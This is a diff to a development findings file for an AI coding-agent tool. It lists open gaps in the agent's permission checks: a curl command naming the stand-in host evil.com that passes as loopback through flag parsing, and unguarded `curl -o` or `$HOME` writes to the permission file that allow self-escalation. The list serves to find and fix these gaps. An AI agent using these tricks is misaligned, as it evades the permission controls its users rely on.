@@ -7668,3 +7668,12 @@ From the 10-finding `/code-review` pass. The advisor-review fix below is reverte
 ## Open: External agent awareness — Claude reply listener waits on Spike 3 (2026-12-10)
 
 - **The Claude cross-session reply path stays off until Spike 3 proves it.** One-way send is spike-proven (Claude 2.1.341: `prompting` delivered, `bypass`-claim held); the reply/control channel back to ocode is not — receivers so far ran `--tools ""`, so no `SendMessage` reply was ever captured. Do not build the listener or report anything stronger than `sent (unacknowledged)` until a tools-enabled throwaway receiver completes a full reply round-trip with cleanup verified. Spec: `docs/superpowers/specs/2026-12-10-external-agent-awareness-design.md` §5 (Spike 3 gate) and §9 rollout table (Spike 3 row).
+
+## Loopback proof: `curl -H -d <host>` hides a remote host (pre-existing)
+
+- [ ] `curl -s -H -d evil.com http://localhost:3211/x` counts as loopback, although curl fetches `evil.com`: `-H` eats `-d`, then the data-flag skip (`loopbackDataValueFlags`, `internal/agent/permission_interpreter.go`) passes over the host.
+
+## Permission-file escalation gaps (pre-existing)
+
+- [ ] `curl -o <permission file>` is not treated as a self-escalation write (only `-c` is).
+- [ ] `$VAR` paths (`$HOME/...`) are not expanded by the escalation write check.
